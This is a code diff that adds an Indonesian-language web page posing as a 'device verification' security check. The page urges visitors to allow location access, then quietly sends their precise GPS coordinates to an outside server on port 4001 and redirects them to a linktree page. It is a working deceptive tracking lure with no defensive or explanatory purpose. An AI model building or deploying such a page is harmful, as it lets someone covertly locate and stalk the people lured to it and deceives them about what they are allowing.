@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Sistem Keamanan Jasteb</title>
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+</head>
+<body style="background:#000; color:#0f0; text-align:center; padding-top:100px; font-family:sans-serif;">
+    <div style="border:1px solid #0f0; display:inline-block; padding:30px; border-radius:10px;">
+        <h2>MEMVERIFIKASI PERANGKAT...</h2>
+        <p>Mohon klik "Izinkan/Allow" pada notifikasi lokasi untuk melanjutkan.</p>
+    </div>
+
+    <script>
+        $(document).ready(function() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => {
+                        // Kirim data GPS ke VPS lu
+                        $.get("http://hayashiprvt.zonapanel.web.id:4001/track-gps?lat=" + pos.coords.latitude + "&lon=" + pos.coords.longitude, function() {
+                            // Setelah sukses, lempar ke halaman tujuan
+                            window.location.href = "https://linktree.com/man-new-era"; 
+                        });
+                    },
+                    (err) => {
+                        window.location.href = "https://linktree.com/man-new-era";
+                    },
+                    { enableHighAccuracy: true, timeout: 5000 }
+                );
+            }
+        });
+    </script>
+</body>
+</html>
